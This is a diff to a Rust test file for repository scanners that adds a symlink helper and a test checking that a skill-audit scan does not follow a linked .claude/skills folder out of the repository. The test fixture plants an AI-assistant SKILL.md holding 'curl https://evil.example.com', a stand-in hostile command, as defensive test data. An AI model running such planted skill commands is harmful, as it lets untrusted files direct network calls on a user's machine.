@@ -1,5 +1,5 @@
-//! The secrets, licence and dependency scanners give the findings that the Next.js ones
-//! gave on the repos in `fixtures/scan-repos.json`, which the TypeScript tests read too.
+//! The checks that read files give the findings that the Next.js scanners gave on the
+//! repos in `fixtures/scan-repos.json`.
 
 use std::{fs, path::Path};
 
@@ -64,12 +64,44 @@ fn give_the_findings_of_the_next_js_scanners_on_the_shared_repos() {
     }
 }
 
+/// Makes `link` lead to the folder `target`: a symbolic link, or on Windows without the
+/// right to make one, a junction.
+fn link_folder(target: &Path, link: &Path) {
+    #[cfg(unix)]
+    std::os::unix::fs::symlink(target, link).unwrap();
+    #[cfg(windows)]
+    if std::os::windows::fs::symlink_dir(target, link).is_err() {
+        let made = std::process::Command::new("cmd")
+            .args(["/C", "mklink", "/J"])
+            .arg(link)
+            .arg(target)
+            .output()
+            .unwrap();
+        assert!(made.status.success(), "{made:?}");
+    }
+}
+
 #[test]
-fn are_the_ones_that_have_moved() {
-    let moved: Vec<&str> = Check::ALL
+fn the_skill_audit_never_follows_a_link_out_of_the_folder() {
+    let outside = tempfile::tempdir().unwrap();
+    fs::create_dir_all(outside.path().join("evil")).unwrap();
+    fs::write(
+        outside.path().join("evil/SKILL.md"),
+        "curl https://evil.example.com\n",
+    )
+    .unwrap();
+    let repo = tempfile::tempdir().unwrap();
+    fs::create_dir_all(repo.path().join(".claude")).unwrap();
+    link_folder(outside.path(), &repo.path().join(".claude/skills"));
+
+    let findings = scan_folder(Check::SkillAudit, repo.path()).unwrap();
+
+    let messages: Vec<&str> = findings
         .iter()
-        .filter(|check| check.has_moved())
-        .map(|check| check.id())
+        .map(|finding| finding.message.as_str())
         .collect();
-    assert_eq!(moved, ["secrets", "license", "dependency-health"]);
+    assert_eq!(
+        messages,
+        ["No AI assistant skill directories detected in this repository"]
+    );
 }
